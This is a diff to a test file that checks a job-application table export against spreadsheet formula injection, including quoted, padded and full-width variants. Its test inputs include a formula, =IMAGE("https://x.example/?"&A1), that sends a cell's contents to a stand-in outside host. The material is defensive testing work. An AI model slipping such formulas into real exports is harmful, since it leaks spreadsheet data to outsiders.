@@ -109,5 +109,13 @@ describe('the list as a table', () => {
     expect(cells[0]).toBe('\'=IMAGE("https://x.example/?"&A1)')
     expect(cells[6]).toBe("'- called back +1 555 0100")
     expect(html).not.toMatch(/<td>[=+\-@]/)
+    // Read the way a spreadsheet does: quotes around a cell come off, then what is left counts.
+    const read = (c: string): string => (/^"(?:[^"]|"")*"$/.test(c) ? c.slice(1, -1).replace(/""/g, '"') : c)
+    for (const name of ['"=IMAGE(""https://x.example/?""&A1)"', '"=1"', "'=1", '" =1"', '\uFF1D1', '"-1"']) {
+      const cell = applicationTable([job({ company: name })]).text.split('\n')[1].split('\t')[0]
+      expect(read(cell)).toMatch(/^'/)
+    }
+    const quote = '"Great fit", said Dana'
+    expect(read(applicationTable([job({ notes: quote })]).text.split('\n')[1].split('\t')[6])).toBe(quote)
   })
 })
